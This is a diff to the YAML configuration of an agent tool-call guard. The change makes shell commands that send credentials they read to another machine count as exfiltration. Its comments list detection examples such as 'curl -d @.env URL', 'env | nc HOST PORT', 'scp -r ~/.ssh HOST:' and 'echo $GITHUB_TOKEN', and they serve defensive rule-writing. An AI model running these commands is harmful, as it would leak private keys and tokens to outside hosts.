@@ -514,8 +514,9 @@ tool_guard:
   decoy_tool: false             # true: inject a decoy tool into requests that declare tools
   # D116/D117: classify tools; heuristics cover common names when lists are empty. A name is matched
   # whatever its style: WebFetch, web-fetch and mcp__server__web_fetch are web_fetch (in these lists too).
-  # What a shell or code tool sends by its own commands (curl -d, scp, git push) is not judged: list
-  # the tool in external_comm_tools to count every call of it as an external call.
+  # What a shell or code tool sends by its own commands counts only when it is a credential the call
+  # reads (see credential_files_private): list the tool in external_comm_tools to count every call of
+  # it as an external call.
   private_data_tools: []         # e.g. ["db_query", "read_file*"]
   external_comm_tools: []        # e.g. ["send_email", "http_*"]
   untrusted_input_tools: []      # e.g. ["web_fetch", "search*"]
@@ -525,7 +526,9 @@ tool_guard:
   # public keys or certificates), it archives or copies a directory of such files (~/.ssh, ~/.aws,
   # the home directory), it prints the environment or a variable that holds a credential by its
   # name (env, printenv, echo $GITHUB_TOKEN), or it runs a command that prints one (gh auth token).
-  # It goes by what is read, not by the lists above. Nothing fires for the call itself.
+  # It goes by what is read, not by the lists above. Nothing fires for the call itself, unless it also
+  # sends what it read to another machine (curl -d @.env URL, env | nc HOST PORT, scp -r ~/.ssh HOST:):
+  # in a session that holds untrusted input that call is a lethal_trifecta, internal hosts included.
   credential_files_private: true
   lethal_trifecta: block         # untrusted input + private data + external call in one session (fetch tools are judged on their arguments)
   tainted_external_calls: alert
